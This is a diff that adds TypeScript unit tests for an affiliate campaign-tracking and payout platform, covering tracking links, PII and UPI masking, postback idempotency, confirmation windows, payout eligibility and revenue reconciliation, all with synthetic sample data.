@@ -13,7 +13,17 @@ import {
   buildExampleTrackingUrl,
   MACRO_TOKEN_LIBRARY,
   DEFAULT_ADVANCED_OPTIONS,
+  SUBMISSION_CONFIRMATION_WINDOW_DAYS,
+  evaluateSubmissionLifecycle,
+  filterConfirmedConversionLedger,
+  buildPaymentIdempotencyKey,
+  validatePayoutEligibility,
+  calculatePaymentSummaryMetrics,
+  calculateRevenueSummaryMetrics,
+  buildReconciledFinancialLedger,
   type CampaignRecord,
+  type PaymentRecord,
+  type BillingTransactionRecord,
 } from './crosx-logic.ts';
 
 const sampleCampaigns: CampaignRecord[] = [
@@ -401,3 +411,1830 @@ test('validateTemplatePreviewSubmission and buildDefaultTemplatePreviewValues va
   assert.equal(emptyResult.missingFields.length, 5);
 });
 
+test('buildCampaignPermanentLinks generates Main Advertiser URL, User Submission URL, and Referral URL with error messages when unconfigured', async () => {
+  const { buildCampaignPermanentLinks } = await import('./crosx-logic.ts');
+  const links = buildCampaignPermanentLinks(sampleCampaigns[0], {
+    templateExists: true,
+    templateName: 'Fintech Tier-1 Lead Intake',
+    referrerId: 'PRT-204',
+  });
+
+  assert.equal(links.trackingUrl.label, '1. Main Advertiser URL');
+  assert.equal(links.trackingUrl.shortLabel, 'Main Advertiser URL');
+  assert.equal(links.trackingUrl.configured, true);
+  assert.equal(links.trackingUrl.errorMessage, null);
+  assert.equal(links.trackingUrl.url.includes('CMP-101'), true);
+
+  assert.equal(links.userSubmissionUrl.label, '2. User Submission URL');
+  assert.equal(links.userSubmissionUrl.shortLabel, 'User Submission URL');
+  assert.equal(links.userSubmissionUrl.configured, true);
+  assert.equal(links.userSubmissionUrl.appRoute.includes('/track/campaign?offer_id=OFR-8101'), true);
+  assert.equal(links.userSubmissionUrl.url.includes('tpl=TPL-01'), true);
+
+  assert.equal(links.referralLink.label, '3. Referral URL');
+  assert.equal(links.referralLink.shortLabel, 'Referral URL');
+  assert.equal(links.referralLink.configured, true);
+  assert.equal(links.referralLink.appRoute.includes('/track/referral?offer_id=OFR-8101'), true);
+  assert.equal(links.referralLink.url.includes('ref_id=PRT-204'), true);
+
+  // Unconfigured template and disabled referral produce clear error messages
+  const unconfiguredLinks = buildCampaignPermanentLinks(
+    {
+      ...sampleCampaigns[0],
+      status: 'draft',
+      templateId: '',
+      referralPayout: 0,
+      advancedOptions: {
+        ...DEFAULT_ADVANCED_OPTIONS,
+        referralFeaturesEnabled: false,
+      },
+    },
+    { templateExists: false }
+  );
+  assert.equal(unconfiguredLinks.trackingUrl.configured, false);
+  assert.equal(Boolean(unconfiguredLinks.trackingUrl.errorMessage), true);
+  assert.equal(unconfiguredLinks.userSubmissionUrl.configured, false);
+  assert.equal(Boolean(unconfiguredLinks.userSubmissionUrl.errorMessage), true);
+  assert.equal(unconfiguredLinks.referralLink.configured, false);
+  assert.equal(Boolean(unconfiguredLinks.referralLink.errorMessage), true);
+});
+
+test('maskEmailAddress and maskIpAddress mask PII safely when enabled', async () => {
+  const { maskEmailAddress, maskIpAddress } = await import('./crosx-logic.ts');
+  assert.equal(maskEmailAddress('aarav.mehta@company.in', false), 'aarav.mehta@company.in');
+  assert.equal(maskEmailAddress('aarav.mehta@company.in', true), 'aar***@company.in');
+  assert.equal(maskIpAddress('103.21.244.14', false), '103.21.244.14');
+  assert.equal(maskIpAddress('103.21.244.14', true), '103.21.244.xxx');
+  assert.equal(maskIpAddress('—', true), '—');
+});
+
+test('evaluateUnifiedPostbackEvent enforces simulation zero payout, contractual INR payout, idempotency, and click IP resolution', async () => {
+  const { evaluateUnifiedPostbackEvent } = await import('./crosx-logic.ts');
+  const context = {
+    canonicalEndpointUrl: 'https://postback.crosx.internal/v2/ingest',
+    globalEnabled: true,
+    campaigns: sampleCampaigns,
+    existingClicks: [
+      {
+        clickId: 'cx_clk_9948210a',
+        campaignId: 'CMP-101',
+        ipAddress: '103.21.244.14',
+        subId: 'ns_in_search_88',
+      },
+    ],
+    existingConversions: [
+      {
+        conversionId: 'conv_existing_01',
+        clickId: 'cx_clk_already_used',
+        eventType: 'kyc_approved',
+        campaignId: 'CMP-101',
+      },
+    ],
+  };
+
+  // 1. Simulation mode never issues real payouts
+  const simRes = evaluateUnifiedPostbackEvent(
+    {
+      method: 'S2S',
+      mode: 'simulation',
+      clickId: 'cx_clk_9948210a',
+      offerId: 'OFR-8101',
+      event: 'kyc_approved',
+      payout: 999999,
+      txId: 'tx_sim_100',
+    },
+    context
+  );
+  assert.equal(simRes.ok, true);
+  assert.equal(simRes.payoutIssuedInr, 0);
+  assert.equal(simRes.normalizedEvent.contractualPayoutInr, 3780); // 45 USD * 84 = ₹3780
+  assert.equal(simRes.resolvedClickIp, '103.21.244.14');
+
+  // 2. Production mode issues contractual INR payout and ignores untrusted client payout override
+  const prodRes = evaluateUnifiedPostbackEvent(
+    {
+      method: 'CRM',
+      mode: 'production',
+      clickId: 'cx_clk_9948210a',
+      offerId: 'OFR-8101',
+      event: 'kyc_approved',
+      payout: 999999,
+      txId: 'tx_prod_101',
+    },
+    context
+  );
+  assert.equal(prodRes.ok, true);
+  assert.equal(prodRes.payoutIssuedInr, 3780);
+  assert.equal(prodRes.normalizedEvent.clientSuppliedPayoutIgnored, true);
+
+  // 3. Idempotency blocks duplicate clickId + event conversion
+  const dupRes = evaluateUnifiedPostbackEvent(
+    {
+      method: 'S2S',
+      mode: 'production',
+      clickId: 'cx_clk_already_used',
+      offerId: 'OFR-8101',
+      event: 'kyc_approved',
+      txId: 'tx_dup_102',
+    },
+    context
+  );
+  assert.equal(dupRes.ok, false);
+  assert.equal(dupRes.duplicateBlocked, true);
+  assert.equal(dupRes.statusCode, 409);
+  assert.equal(dupRes.payoutIssuedInr, 0);
+});
+
+test('evaluateSubmissionLifecycle enforces deterministic 15-day confirmation window, late confirmation flagging, and preserves confirmed conversions', () => {
+  assert.equal(SUBMISSION_CONFIRMATION_WINDOW_DAYS, 15);
+  const nowDate = '2026-10-18T12:00:00Z';
+
+  // 1. Unconfirmed submission within 15 days -> unconfirmed
+  const recentUnconfirmed = evaluateSubmissionLifecycle(
+    {
+      id: 'SUB-1',
+      clickId: 'cx_clk_1',
+      campaignId: 'CMP-101',
+      timestamp: '2026-10-15T12:00:00Z',
+    },
+    [],
+    nowDate
+  );
+  assert.equal(recentUnconfirmed.lifecycleState, 'unconfirmed');
+  assert.equal(recentUnconfirmed.isConfirmedConversion, false);
+  assert.equal(recentUnconfirmed.isExpired, false);
+
+  // 2. Confirmed conversion within 15 days -> confirmed_conversion
+  const confirmedWithinWindow = evaluateSubmissionLifecycle(
+    {
+      id: 'SUB-2',
+      clickId: 'cx_clk_2',
+      campaignId: 'CMP-101',
+      timestamp: '2026-10-10T12:00:00Z',
+    },
+    [
+      {
+        conversionId: 'CNV-2',
+        clickId: 'cx_clk_2',
+        campaignId: 'CMP-101',
+        status: 'Approved',
+        timestamp: '2026-10-12T12:00:00Z',
+      },
+    ],
+    nowDate
+  );
+  assert.equal(confirmedWithinWindow.lifecycleState, 'confirmed_conversion');
+  assert.equal(confirmedWithinWindow.isConfirmedConversion, true);
+  assert.equal(confirmedWithinWindow.matchedConversionId, 'CNV-2');
+
+  // 3. Unconfirmed submission older than 15 days -> expired
+  const expiredUnconfirmed = evaluateSubmissionLifecycle(
+    {
+      id: 'SUB-3',
+      clickId: 'cx_clk_3',
+      campaignId: 'CMP-101',
+      timestamp: '2026-09-28T10:00:00Z', // > 15 days before 2026-10-18
+    },
+    [],
+    nowDate
+  );
+  assert.equal(expiredUnconfirmed.lifecycleState, 'expired');
+  assert.equal(expiredUnconfirmed.isExpired, true);
+  assert.equal(expiredUnconfirmed.isConfirmedConversion, false);
+
+  // 4. Already confirmed submission older than 15 days -> remains confirmed_conversion (never overwritten by expiration)
+  const confirmedOlder = evaluateSubmissionLifecycle(
+    {
+      id: 'SUB-4',
+      clickId: 'cx_clk_4',
+      campaignId: 'CMP-101',
+      timestamp: '2026-09-20T10:00:00Z',
+    },
+    [
+      {
+        conversionId: 'CNV-4',
+        clickId: 'cx_clk_4',
+        campaignId: 'CMP-101',
+        status: 'Approved',
+        timestamp: '2026-09-22T10:00:00Z',
+      },
+    ],
+    nowDate
+  );
+  assert.equal(confirmedOlder.lifecycleState, 'confirmed_conversion');
+  assert.equal(confirmedOlder.isConfirmedConversion, true);
+  assert.equal(confirmedOlder.isExpired, false);
+
+  // 5. Late confirmation arriving > 15 days after submission -> late_confirmation_review
+  const lateConfirmation = evaluateSubmissionLifecycle(
+    {
+      id: 'SUB-5',
+      clickId: 'cx_clk_5',
+      campaignId: 'CMP-101',
+      timestamp: '2026-09-20T10:00:00Z',
+    },
+    [
+      {
+        conversionId: 'CNV-5',
+        clickId: 'cx_clk_5',
+        campaignId: 'CMP-101',
+        status: 'Approved',
+        timestamp: '2026-10-10T10:00:00Z', // 20 days after submission
+      },
+    ],
+    nowDate
+  );
+  assert.equal(lateConfirmation.lifecycleState, 'late_confirmation_review');
+  assert.equal(lateConfirmation.isLateConfirmation, true);
+});
+
+test('filterConfirmedConversionLedger excludes Pending and Failed records from the primary Conversion Ledger', () => {
+  const records = [
+    { id: 'CNV-1', status: 'Approved' },
+    { id: 'CNV-2', status: 'pending' },
+    { id: 'CNV-3', status: 'Failed' },
+    { id: 'CNV-4', status: 'Chargeback' },
+  ];
+  const filtered = filterConfirmedConversionLedger(records);
+  assert.deepEqual(
+    filtered.map((r) => r.id),
+    ['CNV-1', 'CNV-4']
+  );
+});
+
+test('calculateDashboardKPIs deduplicates unique submissions, checks active campaign schedules, and calculates Total Payment (INR)', () => {
+  const kpis = calculateDashboardKPIs(sampleCampaigns, undefined, {
+    referenceDate: new Date('2026-10-18T12:00:00Z'),
+    submissions: [
+      { id: 'SUB-101' },
+      { id: 'SUB-102' },
+      { id: 'SUB-101' }, // duplicate ID should be deduplicated
+    ],
+  });
+  assert.equal(kpis.totalCampaigns, 2);
+  assert.equal(kpis.activeCampaigns, 1); // CMP-101 is active, CMP-102 is paused
+  assert.equal(kpis.totalSubmissions, 2);
+  assert.equal(kpis.totalConversions, 600);
+  assert.equal(kpis.totalRevenue, 2688000);
+  assert.equal(kpis.totalPayment, 1932000);
+});
+
+test('validatePayoutEligibility enforces conversion eligibility and blocks duplicate payouts via idempotency keys', () => {
+  const existingPayments = [
+    {
+      id: 'PAY-9001',
+      campaignId: 'CMP-8492',
+      relatedConversionId: 'conv_8821901',
+      recipientType: 'User' as const,
+      status: 'Paid' as const,
+      idempotencyKey: buildPaymentIdempotencyKey(
+        'CMP-8492',
+        'conv_8821901',
+        'User'
+      ),
+    },
+  ];
+
+  const conversions = [
+    {
+      conversionId: 'conv_8821901',
+      campaignId: 'CMP-8492',
+      status: 'approved',
+    },
+    {
+      conversionId: 'conv_8821999',
+      campaignId: 'CMP-8492',
+      status: 'approved',
+    },
+  ];
+
+  // 1. Duplicate request for same conversion + User is blocked
+  const dupRes = validatePayoutEligibility(
+    {
+      campaignId: 'CMP-8492',
+      relatedConversionId: 'conv_8821901',
+      recipientType: 'User',
+      amountInr: 5712,
+    },
+    existingPayments,
+    conversions
+  );
+  assert.equal(dupRes.eligible, false);
+  assert.equal(dupRes.duplicateBlocked, true);
+  assert.equal(dupRes.existingPaymentId, 'PAY-9001');
+
+  // 2. Referral payout for the same conversion is allowed (distinct recipientType -> distinct idempotencyKey)
+  const refRes = validatePayoutEligibility(
+    {
+      campaignId: 'CMP-8492',
+      relatedConversionId: 'conv_8821901',
+      recipientType: 'Referral',
+      amountInr: 420,
+    },
+    existingPayments,
+    conversions
+  );
+  assert.equal(refRes.eligible, true);
+  assert.equal(refRes.duplicateBlocked, false);
+
+  // 3. New confirmed conversion is eligible
+  const newRes = validatePayoutEligibility(
+    {
+      campaignId: 'CMP-8492',
+      relatedConversionId: 'conv_8821999',
+      recipientType: 'User',
+      amountInr: 5712,
+    },
+    existingPayments,
+    conversions
+  );
+  assert.equal(newRes.eligible, true);
+  assert.equal(newRes.duplicateBlocked, false);
+});
+
+test('calculatePaymentSummaryMetrics separates verified production Paid amounts from Sandbox Mock tests and distinguishes User vs Referral payouts', () => {
+  const samplePayments: PaymentRecord[] = [
+    {
+      id: 'PAY-1',
+      recipientName: 'User One',
+      recipientIdentifier: 'u1@okicici',
+      recipientType: 'User',
+      campaignId: 'CMP-8492',
+      offerId: 'OFR-8492',
+      campaignName: 'Vanguard',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'conv_1',
+      paymentMethod: 'UPI',
+      sourceAmount: 5000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 5000,
+      status: 'Paid',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'UTR-1001',
+      idempotencyKey: 'idem_1',
+      createdDate: '2026-10-18T08:00:00Z',
+      paidDate: '2026-10-18T08:30:00Z',
+      auditTrail: [],
+    },
+    {
+      id: 'PAY-2',
+      recipientName: 'Referrer One',
+      recipientIdentifier: 'r1@okicici',
+      recipientType: 'Referral',
+      campaignId: 'CMP-8492',
+      offerId: 'OFR-8492',
+      campaignName: 'Vanguard',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'REF-1',
+      paymentMethod: 'IMPS',
+      sourceAmount: 500,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 500,
+      status: 'Paid',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'IMPS-1002',
+      idempotencyKey: 'idem_2',
+      createdDate: '2026-10-18T09:00:00Z',
+      paidDate: '2026-10-18T09:30:00Z',
+      auditTrail: [],
+    },
+    {
+      id: 'PAY-3',
+      recipientName: 'Sandbox Tester',
+      recipientIdentifier: 'test@sandbox',
+      recipientType: 'User',
+      campaignId: 'CMP-8492',
+      offerId: 'OFR-8492',
+      campaignName: 'Vanguard',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'conv_mock',
+      paymentMethod: 'UPI',
+      sourceAmount: 2000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 2000,
+      status: 'Paid',
+      executionMode: 'sandbox_mock',
+      gatewayReference: 'MOCK-SANDBOX-1',
+      idempotencyKey: 'idem_3',
+      createdDate: '2026-10-18T10:00:00Z',
+      paidDate: '2026-10-18T10:01:00Z',
+      auditTrail: [],
+    },
+    {
+      id: 'PAY-4',
+      recipientName: 'Pending User',
+      recipientIdentifier: 'p@okicici',
+      recipientType: 'User',
+      campaignId: 'CMP-8492',
+      offerId: 'OFR-8492',
+      campaignName: 'Vanguard',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'conv_4',
+      paymentMethod: 'NEFT',
+      sourceAmount: 3000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 3000,
+      status: 'Pending',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'AWAITING-DISPATCH',
+      idempotencyKey: 'idem_4',
+      createdDate: '2026-10-18T11:00:00Z',
+      paidDate: null,
+      auditTrail: [],
+    },
+    {
+      id: 'PAY-5',
+      recipientName: 'Failed User',
+      recipientIdentifier: 'f@okicici',
+      recipientType: 'User',
+      campaignId: 'CMP-8492',
+      offerId: 'OFR-8492',
+      campaignName: 'Vanguard',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'conv_5',
+      paymentMethod: 'UPI',
+      sourceAmount: 1200,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 1200,
+      status: 'Failed',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'ERR-TIMEOUT',
+      idempotencyKey: 'idem_5',
+      createdDate: '2026-10-18T12:00:00Z',
+      paidDate: null,
+      auditTrail: [],
+    },
+  ];
+
+  const metrics = calculatePaymentSummaryMetrics(samplePayments);
+  assert.equal(metrics.totalPaymentsCount, 5);
+  assert.equal(metrics.paidAmountInr, 5500); // 5000 User + 500 Referral (excludes 2000 sandbox_mock!)
+  assert.equal(metrics.userPaidInr, 5000);
+  assert.equal(metrics.referralPaidInr, 500);
+  assert.equal(metrics.sandboxPaidAmountInr, 2000);
+  assert.equal(metrics.pendingAmountInr, 3000);
+  assert.equal(metrics.failedAmountInr, 1200);
+});
+
+test('calculateRevenueSummaryMetrics and buildReconciledFinancialLedger reconcile Billings Received, Payments Made, Outstanding Balance, and Net Margin', () => {
+  const billings: BillingTransactionRecord[] = [
+    {
+      id: 'BIL-1',
+      invoiceNumber: 'INV-01',
+      advertiserName: 'Vanguard Financial',
+      campaignId: 'CMP-101',
+      offerId: 'OFR-8101',
+      campaignName: 'Apex Fintech Q4 Acquisition',
+      sourceAmount: 50000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 50000,
+      status: 'Received',
+      paymentMethod: 'RTGS',
+      gatewayReference: 'RTGS-01',
+      idempotencyKey: 'idem_b1',
+      billingPeriod: '2026-10',
+      transactionDate: '2026-10-15T10:00:00Z',
+    },
+    {
+      id: 'BIL-2',
+      invoiceNumber: 'INV-02',
+      advertiserName: 'Vanguard Financial',
+      campaignId: 'CMP-101',
+      offerId: 'OFR-8101',
+      campaignName: 'Apex Fintech Q4 Acquisition',
+      sourceAmount: 20000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 20000,
+      status: 'Unpaid Invoice',
+      paymentMethod: 'Net-15',
+      gatewayReference: 'INV-DUE',
+      idempotencyKey: 'idem_b2',
+      billingPeriod: '2026-10',
+      transactionDate: '2026-10-18T10:00:00Z',
+    },
+  ];
+
+  const payments: PaymentRecord[] = [
+    {
+      id: 'PAY-10',
+      recipientName: 'Aarav',
+      recipientIdentifier: 'aarav@okicici',
+      recipientType: 'User',
+      campaignId: 'CMP-101',
+      offerId: 'OFR-8101',
+      campaignName: 'Apex Fintech Q4 Acquisition',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'conv_10',
+      paymentMethod: 'UPI',
+      sourceAmount: 15000,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 15000,
+      status: 'Paid',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'UTR-10',
+      idempotencyKey: 'idem_p10',
+      createdDate: '2026-10-16T10:00:00Z',
+      paidDate: '2026-10-16T10:30:00Z',
+      auditTrail: [],
+    },
+    {
+      id: 'PAY-11',
+      recipientName: 'Vikram',
+      recipientIdentifier: 'vikram@okicici',
+      recipientType: 'Referral',
+      campaignId: 'CMP-101',
+      offerId: 'OFR-8101',
+      campaignName: 'Apex Fintech Q4 Acquisition',
+      advertiserName: 'Vanguard Financial',
+      relatedConversionId: 'REF-11',
+      paymentMethod: 'IMPS',
+      sourceAmount: 2500,
+      sourceCurrency: 'INR',
+      exchangeRateToInr: 1,
+      amountInr: 2500,
+      status: 'Paid',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'IMPS-11',
+      idempotencyKey: 'idem_p11',
+      createdDate: '2026-10-16T11:00:00Z',
+      paidDate: '2026-10-16T11:30:00Z',
+      auditTrail: [],
+    },
+  ];
+
+  const rev = calculateRevenueSummaryMetrics(billings, payments, sampleCampaigns);
+  assert.equal(rev.totalBillingsReceivedInr, 50000); // Excludes 20000 Unpaid Invoice
+  assert.equal(rev.unpaidInvoicesInr, 20000);
+  assert.equal(rev.totalPaymentsMadeInr, 17500); // 15000 User + 2500 Referral
+  assert.equal(rev.outstandingBalanceInr, 32500); // 50000 - 17500
+  assert.equal(rev.recognizedGrossBillingsInr, 70000); // 50000 + 20000
+  assert.equal(rev.netRevenueMarginInr, 52500); // 70000 - 17500
+
+  const ledger = buildReconciledFinancialLedger(billings, payments);
+  assert.equal(ledger.length, 4);
+  assert.equal(
+    ledger.filter((e) => e.direction === 'Credit').length,
+    2
+  );
+  assert.equal(
+    ledger.filter((e) => e.direction === 'Debit').length,
+    2
+  );
+});
+
+test('validateAndNormalizeUpiId, maskUpiId, and hashUpiId enforce NPCI VPA format, normalize casing, and mask sensitive handles', async () => {
+  const { validateAndNormalizeUpiId, maskUpiId, hashUpiId } = await import(
+    './crosx-logic.ts'
+  );
+
+  const valid = validateAndNormalizeUpiId('  Aarav.Mehta@OKICICI  ');
+  assert.equal(valid.valid, true);
+  assert.equal(valid.normalizedUpi, 'aarav.mehta@okicici');
+  assert.equal(valid.maskedUpi, 'aa***a@okicici');
+  assert.equal(valid.upiHash, hashUpiId('aarav.mehta@okicici'));
+
+  const invalidNoAt = validateAndNormalizeUpiId('aarav.okicici');
+  assert.equal(invalidNoAt.valid, false);
+  assert.equal(Boolean(invalidNoAt.error), true);
+
+  const invalidSpace = validateAndNormalizeUpiId('aarav mehta@okicici');
+  assert.equal(invalidSpace.valid, false);
+
+  assert.equal(maskUpiId('ab@ybl'), 'a***@ybl');
+});
+
+test('evaluateUniversalCampaignTracker builds real persisted timeline, computes next milestone guidance, and isolates user data', async () => {
+  const { evaluateUniversalCampaignTracker, hashUpiId } = await import(
+    './crosx-logic.ts'
+  );
+
+  const submissions = [
+    {
+      id: 'SUB-1001',
+      campaignId: 'CMP-101',
+      clickId: 'cx_clk_u1',
+      subId: 'sub_01',
+      leadEmail: 'u1@example.com',
+      userData: { upi_hash: hashUpiId('userone@okicici') },
+      status: 'verified' as const,
+      timestamp: '2026-10-18T08:00:00Z',
+    },
+  ];
+
+  const conversions = [
+    {
+      id: 'CNV-1001',
+      conversionId: 'conv_u1',
+      clickId: 'cx_clk_u1',
+      campaignId: 'CMP-101',
+      eventType: 'kyc_approved',
+      payout: 45,
+      sourceCurrency: 'USD' as const,
+      exchangeRateToInr: 84,
+      status: 'approved' as const,
+      timestamp: '2026-10-18T09:00:00Z',
+    },
+  ];
+
+  const payments: PaymentRecord[] = [
+    {
+      id: 'PAY-1001',
+      recipientName: 'User One',
+      recipientIdentifier: 'userone@okicici',
+      recipientType: 'User',
+      campaignId: 'CMP-101',
+      offerId: 'OFR-8101',
+      campaignName: 'Apex Fintech Q4 Acquisition',
+      advertiserName: 'Apex Financial',
+      relatedConversionId: 'conv_u1',
+      paymentMethod: 'UPI',
+      sourceAmount: 45,
+      sourceCurrency: 'USD',
+      exchangeRateToInr: 84,
+      amountInr: 3780,
+      status: 'Paid',
+      executionMode: 'live_reconciled',
+      gatewayReference: 'UTR-998877',
+      idempotencyKey: 'idem_u1',
+      createdDate: '2026-10-18T09:10:00Z',
+      paidDate: '2026-10-18T09:30:00Z',
+      auditTrail: [],
+    },
+  ];
+
+  // 1. User One sees their full persisted completed timeline
+  const res1 = evaluateUniversalCampaignTracker(
+    {
+      campaignIdOrOfferId: 'OFR-8101',
+      rawUpiId: 'userone@okicici',
+    },
+    {
+      campaigns: sampleCampaigns,
+      submissions,
+      conversions,
+      payments,
+    }
+  );
+  assert.equal(res1.ok, true);
+  assert.equal(res1.maskedUpi, 'us***e@okicici');
+  assert.equal(res1.currentEventStatus, 'Payment Completed');
+  assert.equal(res1.overallProgressPercent, 100);
+  assert.equal(res1.nextMilestoneGuidance, null);
+  assert.equal(res1.submissionId, 'SUB-1001');
+  assert.equal(res1.conversionId, 'conv_u1');
+  assert.equal(res1.paymentId, 'PAY-1001');
+
+  // 2. User Two on the same campaign cannot see User One's submission, conversion, or payment
+  const res2 = evaluateUniversalCampaignTracker(
+    {
+      campaignIdOrOfferId: 'OFR-8101',
+      rawUpiId: 'usertwo@ybl',
+    },
+    {
+      campaigns: sampleCampaigns,
+      submissions,
+      conversions,
+      payments,
+    }
+  );
+  assert.equal(res2.ok, true);
+  assert.equal(res2.hasPersistedSubmission, false);
+  assert.equal(res2.submissionId, null);
+  assert.equal(res2.conversionId, null);
+  assert.equal(res2.paymentId, null);
+  assert.equal(
+    res2.currentEventStatus,
+    'Tracking Initiated · Awaiting Submission'
+  );
+  assert.equal(Boolean(res2.nextMilestoneGuidance), true);
+  assert.equal(
+    res2.nextMilestoneGuidance?.currentMilestone,
+    'Submission Received'
+  );
+});
+
+test('evaluateUniversalReferralTracker enforces Same-UPI policy, custom referral payout overrides, and separates attribution, qualification, and payment completion', async () => {
+  const {
+    evaluateUniversalReferralTracker,
+    getCampaignEffectiveReferralPayoutInINR,
+  } = await import('./crosx-logic.ts');
+
+  const customCampaign: CampaignRecord = {
+    ...sampleCampaigns[0],
+    id: 'CMP-8492',
+    offerId: 'OFR-8492',
+    referralPayout: 288,
+    currency: 'INR',
+    exchangeRateToInr: 1,
+    advancedOptions: {
+      ...DEFAULT_ADVANCED_OPTIONS,
+      referralFeaturesEnabled: true,
+      referralLinkedEventId: 'kyc_approved',
+      customPayoutEnabled: true,
+      customPayoutOverrides: [
+        {
+          id: 'cpo-1',
+          eventIdentifier: 'kyc_approved',
+          advertiserPayoutInr: 7728,
+          userPayoutInr: 5712,
+          referralPayoutInr: 420,
+          updatedAt: '2026-10-01',
+        },
+      ],
+    },
+  };
+
+  const eff = getCampaignEffectiveReferralPayoutInINR(customCampaign);
+  assert.equal(eff.amountInr, 420);
+  assert.equal(eff.isCustomOverride, true);
+
+  // 1. Same-UPI between referrer and referred user is blocked
+  const sameUpiRes = evaluateUniversalReferralTracker(
+    {
+      campaignIdOrOfferId: 'OFR-8492',
+      referrerName: 'Karan Malhotra',
+      referrerUpiId: 'karan@ybl',
+      referredUserName: 'Karan Alt',
+      referredUserUpiId: 'KARAN@YBL',
+    },
+    {
+      campaigns: [customCampaign],
+      referrals: [],
+      submissions: [],
+      payments: [],
+    }
+  );
+  assert.equal(sameUpiRes.ok, false);
+  assert.equal(sameUpiRes.sameUpiCollisionBlocked, true);
+
+  // 2. Authorized referrer sees their attributed vs qualified vs paid records
+  const authRes = evaluateUniversalReferralTracker(
+    {
+      campaignIdOrOfferId: 'OFR-8492',
+      referrerName: 'Vikramaditya Rao',
+      referrerUpiId: 'vikram@okicici',
+    },
+    {
+      campaigns: [customCampaign],
+      referrals: [
+        {
+          id: 'REF-9401',
+          campaignId: 'CMP-8492',
+          offerId: 'OFR-8492',
+          campaignName: 'Vanguard NeoBank Premier Card',
+          referrerName: 'Vikramaditya Rao',
+          referrerId: 'PRT-204',
+          referrerEmail: 'v.rao@finpartners.in',
+          referredUserName: 'Ananya Deshmukh',
+          referredUserEmail: 'ananya@in.com',
+          referredUpiHash: 'upi_sha256_99a1b2c3d4',
+          sameUpiFlagged: false,
+          linkedEventIdentifier: 'kyc_approved',
+          attributionModel: 'first_referrer',
+          conversionCompleted: true,
+          payoutAmount: 420,
+          currency: 'INR',
+          exchangeRateToInr: 1,
+          status: 'approved',
+          notes: 'Approved',
+          createdAt: '2026-10-19T09:14:00Z',
+        },
+        {
+          id: 'REF-9406',
+          campaignId: 'CMP-8492',
+          offerId: 'OFR-8492',
+          campaignName: 'Vanguard NeoBank Premier Card',
+          referrerName: 'Vikramaditya Rao',
+          referrerId: 'PRT-204',
+          referrerEmail: 'v.rao@finpartners.in',
+          referredUserName: 'Priya Subramanian',
+          referredUserEmail: 'priya@in.com',
+          referredUpiHash: 'upi_sha256_31f8d2a9c0',
+          sameUpiFlagged: false,
+          linkedEventIdentifier: 'kyc_approved',
+          attributionModel: 'first_referrer',
+          conversionCompleted: true,
+          payoutAmount: 420,
+          currency: 'INR',
+          exchangeRateToInr: 1,
+          status: 'pending',
+          notes: 'Pending review',
+          createdAt: '2026-10-19T11:05:00Z',
+        },
+      ],
+      submissions: [],
+      payments: [
+        {
+          id: 'PAY-9002',
+          recipientName: 'Vikramaditya Rao',
+          recipientIdentifier: 'PRT-204',
+          recipientType: 'Referral',
+          campaignId: 'CMP-8492',
+          offerId: 'OFR-8492',
+          campaignName: 'Vanguard NeoBank Premier Card',
+          advertiserName: 'Vanguard Financial',
+          relatedConversionId: 'REF-9401',
+          paymentMethod: 'IMPS',
+          sourceAmount: 420,
+          sourceCurrency: 'INR',
+          exchangeRateToInr: 1,
+          amountInr: 420,
+          status: 'Paid',
+          executionMode: 'live_reconciled',
+          gatewayReference: 'IMPS-8829104412',
+          idempotencyKey: 'idem_ref_1',
+          createdDate: '2026-10-19T09:30:00Z',
+          paidDate: '2026-10-19T10:00:00Z',
+          auditTrail: [],
+        },
+      ],
+    }
+  );
+  assert.equal(authRes.ok, true);
+  assert.equal(authRes.authorizedRecords.length, 2);
+
+  // REF-9401 is Qualified, Eligible, and Paid
+  const r1 = authRes.authorizedRecords.find((r) => r.referralId === 'REF-9401')!;
+  assert.equal(r1.qualificationStatus, 'Qualified');
+  assert.equal(r1.payoutEligibilityStatus, 'Eligible for Payout');
+  assert.equal(r1.paymentStatus, 'Paid');
+  assert.equal(r1.configuredReferralPayoutInr, 420);
+
+  // REF-9406 is Attributed (Pending Qualification), Not Yet Eligible, and Not Queued
+  const r2 = authRes.authorizedRecords.find((r) => r.referralId === 'REF-9406')!;
+  assert.equal(r2.currentReferralStatus, 'Attributed (Pending Qualification)');
+  assert.equal(r2.payoutEligibilityStatus, 'Not Yet Eligible');
+  assert.equal(r2.paymentStatus, 'Not Queued');
+});
+
+// ============================================================================
+// 24. Shareable Universal Tracker URLs & Click Deduplication / Bot Filtering
+// ============================================================================
+test('buildUniversalShareableTrackerLinks derives stable public /track/campaign and /track/referral URLs from runtime origin without trailing slashes', async () => {
+  const { buildUniversalShareableTrackerLinks } = await import('./crosx-logic.ts');
+
+  const prodLinks = buildUniversalShareableTrackerLinks('https://ops.crosx.in/');
+  assert.equal(prodLinks.origin, 'https://ops.crosx.in');
+  assert.equal(
+    prodLinks.campaignTrackerUrl,
+    'https://ops.crosx.in/track/campaign'
+  );
+  assert.equal(
+    prodLinks.referralTrackerUrl,
+    'https://ops.crosx.in/track/referral'
+  );
+  assert.equal(prodLinks.campaignTrackerRoute, '/track/campaign');
+  assert.equal(prodLinks.referralTrackerRoute, '/track/referral');
+});
+
